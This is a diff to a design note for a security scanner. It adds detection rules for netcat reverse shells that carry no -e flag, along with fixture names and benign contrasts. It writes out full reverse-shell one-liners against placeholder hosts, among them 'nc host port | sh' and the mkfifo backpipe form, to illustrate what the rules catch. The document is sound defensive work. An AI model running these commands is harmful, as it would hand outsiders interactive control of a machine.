@@ -249,15 +249,33 @@ Two HIGH sink rules now catch them:
   listener or tunnel with no `EXEC`/`SYSTEM` (`socat TCP-LISTEN:8080,fork
   TCP:localhost:80`) and prose about socat stay clean.
 
-Not covered: `netcat -e cmd.exe` (a bare non-shell program name) and the
-named-pipe form (`mkfifo f; sh -i < f 2>&1 | nc host port > f`), where nc itself
-carries no exec flag.
+Two more HIGH rules catch the netcat reverse shells that carry **no** `-e`/`-c`
+flag, so the command-execution rule above never saw them:
+
+- **socket output run as commands.** `nc`/`ncat`/`netcat` piped into a *bare*
+  interpreter — `nc host port | sh`, `nc host 4444 | /bin/bash`, `… | bash -i 2>&1`,
+  and the nc-first named-pipe spelling (`nc host port < /tmp/f | /bin/sh > /tmp/f`).
+  A `sudo`/`xargs`/`env` wrapper is allowed, and flags/redirections may follow the
+  interpreter, but no other argument: an interpreter handed a script file or an
+  inline program (`nc host 7000 | python3 parse.py`, `… | sh -c '<fixed>'`) reads
+  the socket as data, not as its program, and stays clean — as does a plain upload
+  (`cat report.json | nc host 9000`) and a port check piped to a non-shell
+  (`nc -vz host 443 | grep open`).
+- **mkfifo backpipe.** An interactive shell piped into netcat, the other half of
+  the classic FIFO shell: `cat /tmp/f | /bin/sh -i 2>&1 | nc host port > /tmp/f`,
+  `bash -i | nc host 4444`. The `-i` interactive flag feeding a `| nc` is
+  categorically a reverse shell; a plain interactive shell (`bash -i`) or one
+  piped to a non-netcat sink does not match.
+
+Still not covered: `netcat -e cmd.exe` (a bare non-shell program name).
 
 None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures:
 `malicious-nc-revshell`, `malicious-nc-revshell-path` (`/usr/bin/nc -e`),
-`malicious-socat-revshell` and `malicious-socat-revshell-quoted` (`'EXEC:/bin/sh'`)
-(FAIL), `benign-nc-portcheck` (port checks, bare and by path, and a plain tunnel,
-PASS).
+`malicious-socat-revshell` and `malicious-socat-revshell-quoted` (`'EXEC:/bin/sh'`),
+`malicious-nc-backpipe-revshell` (both FIFO spellings) and `malicious-nc-pipe-shell`
+(`nc … | /bin/bash`, `ncat … | bash -i`) (FAIL), `benign-nc-portcheck` (port checks,
+bare and by path, and a plain tunnel) and `benign-nc-pipe` (nc piped to a parser,
+to `grep`, and a plain upload) (PASS).
 
 ## File uploads, environment dumps and raw sockets
 
